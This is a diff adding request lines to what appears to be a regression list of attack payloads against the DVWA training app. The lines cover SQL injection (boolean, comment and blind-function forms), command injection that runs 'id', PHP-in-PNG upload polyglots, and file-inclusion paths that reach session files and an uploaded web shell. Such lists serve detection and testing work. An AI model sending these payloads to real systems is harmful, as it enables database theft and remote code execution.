@@ -6750,3 +6750,27 @@ POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlenco
 POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=a%3Did%0A%24a&Submit=Submit"
 POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=A%3Did%3B%24A&Submit=Submit"
 GET /?cmd=a%3Did%3B%24a
+
+# --- BaaRai/ARTEX DVWA regressions: quote-boolean-comment SQLi, SQL metadata
+#     and extended blind functions, PHP short-tag PNG polyglots, and absolute
+#     OS/temp-path LFI ---
+GET /vulnerabilities/sqli/?id=1%23%27%20OR%202--%20-&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=-1%23%27%20OR%200--%20-&Submit=Submit
+GET /?id=1%27%20OR%20true%23
+GET /?id=1%27%20AND%20%210%2F%2A
+POST /login header="Content-Type: application/x-www-form-urlencoded" body="username=admin%27%20OR%201--%20-&password=x"
+GET /vulnerabilities/sqli/?id=1%23%27%20OR%20database()%3D0x64767761--%20-&Submit=Submit
+GET /?id=1%27%20AND%20version()%20LIKE%20%2710%25%27
+GET /?id=1%27%20OR%20locate(%27d%27,database())%3E0--%20-
+GET /?id=1%27%20OR%20instr(database(),%27d%27)%3D1--%20-
+GET /?id=1%27%20OR%20strcmp(database(),%27dvwa%27)%3D0--%20-
+GET /?id=1%27%20OR%20reverse(database())%20LIKE%20%27aw%25%27--%20-
+GET /?id=1%27%20OR%20if(database()%20LIKE%20%27d%25%27,1,0)--%20-
+POST /vulnerabilities/upload/ header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-png-php-short-tag-semi.bin
+POST /vulnerabilities/upload/ header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/upload-png-php-short-tag-call.bin
+GET /vulnerabilities/fi/?page=/tmp/kunato-lab-agentic-canary
+GET /vulnerabilities/fi/?page=/tmp/./kunato-lab-agentic-canary
+GET /vulnerabilities/fi/?page=/var/www/html/vulnerabilities/fi/source/low.php
+GET /vulnerabilities/fi/?page=/var/www/html/hackable/uploads/sh1.png&c=id
+GET /?template=/var/lib/php/sessions/sess_1234
+GET /?include=/var/tmp/payload.inc
